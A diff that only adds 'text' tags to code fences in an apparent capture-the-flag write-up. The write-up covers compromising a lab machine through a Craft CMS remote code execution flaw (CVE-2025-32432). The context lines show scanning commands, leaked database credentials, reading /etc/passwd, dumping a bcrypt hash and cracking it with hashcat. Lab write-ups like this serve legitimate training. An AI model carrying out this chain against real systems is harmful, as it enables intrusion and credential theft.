@@ -35,7 +35,7 @@ The observations in this case inform a review of vulnerability remediation and s
 
 ## Attack Chain Overview
 
-```
+```text
 Craft CMS 5.6.16 unauthenticated RCE (CVE-2025-32432)
    → DB credentials + reverse shell as www-data
    → MySQL user table → bcrypt hash → hashcat → adam:darkangel
@@ -70,7 +70,7 @@ nmap -sVC -p22,80 $TARGET -oN service
 ```
 
 **Output:**
-```
+```text
 22/tcp open  ssh     OpenSSH 8.9p1 Ubuntu 3ubuntu0.15 (Ubuntu Linux; protocol 2.0)
 | ssh-hostkey:
 |   256 3e:ea:45:4b:c5:d1:6d:6f:e2:d4:d1:3b:0a:3d:a9:4f (ECDSA)
@@ -98,7 +98,7 @@ gobuster dir -u http://orion.htb -w /usr/share/seclists/Discovery/Web-Content/Di
 ```
 
 **Output:**
-```
+```text
 index                (Status: 200) [Size: 12272]
 admin                (Status: 302) [Size: 0] [--> http://orion.htb/admin/login]
 assets               (Status: 301) [Size: 178] [--> http://orion.htb/assets/]
@@ -108,7 +108,7 @@ p1                   (Status: 200) [Size: 12272]
 
 The `/admin` panel and the `/api` endpoint (which leaks the framework version) were immediately interesting:
 
-```
+```text
 http://orion.htb/api → nginx/1.18.0 Yii Framework/2.0.51
 http://orion.htb/admin/login → Craft CMS 5.6.16
 ```
@@ -129,7 +129,7 @@ python3 craftcms_rce_php_check.py -u http://orion.htb
 ```
 
 **Output:**
-```
+```text
 Total URLs scanned: 1
 Vulnerable sites: 1
 Detailed results saved to vulnerable.txt
@@ -143,7 +143,7 @@ cat exploit_response_*.html
 ```
 
 **Output:**
-```
+```text
 CRAFT_DB_USER = root
 CRAFT_DB_PASSWORD = SuperSecureCraft123Pass!
 CRAFT_DB_DATABASE = orion
@@ -185,7 +185,7 @@ cat /etc/passwd | grep bash
 ```
 
 **Output:**
-```
+```text
 root:x:0:0:root:/root:/bin/bash
 adam:x:1000:1000::/home/adam:/bin/bash
 ```
@@ -199,7 +199,7 @@ select * from users;
 ```
 
 **Output:**
-```
+```text
 adam@orion.htb | $2y$13$e9zuohgFZzGtbQalcn9Mz.5PJbjxobO0GMbXo8NHp3P/B42LUg0lS
 ```
 
@@ -218,7 +218,7 @@ hashcat -m 3200 hash.txt --show
 ```
 
 **Output:**
-```
+```text
 $2y$13$e9zuohgFZzGtbQalcn9Mz.5PJbjxobO0GMbXo8NHp3P/B42LUg0lS:darkangel
 ```
 
@@ -250,7 +250,7 @@ ss -tulpn
 
 `ss -tulpn` revealed an internal-only listener on port 23:
 
-```
+```text
 tcp  LISTEN  0  10  127.0.0.1:23  0.0.0.0:*
 ```
 
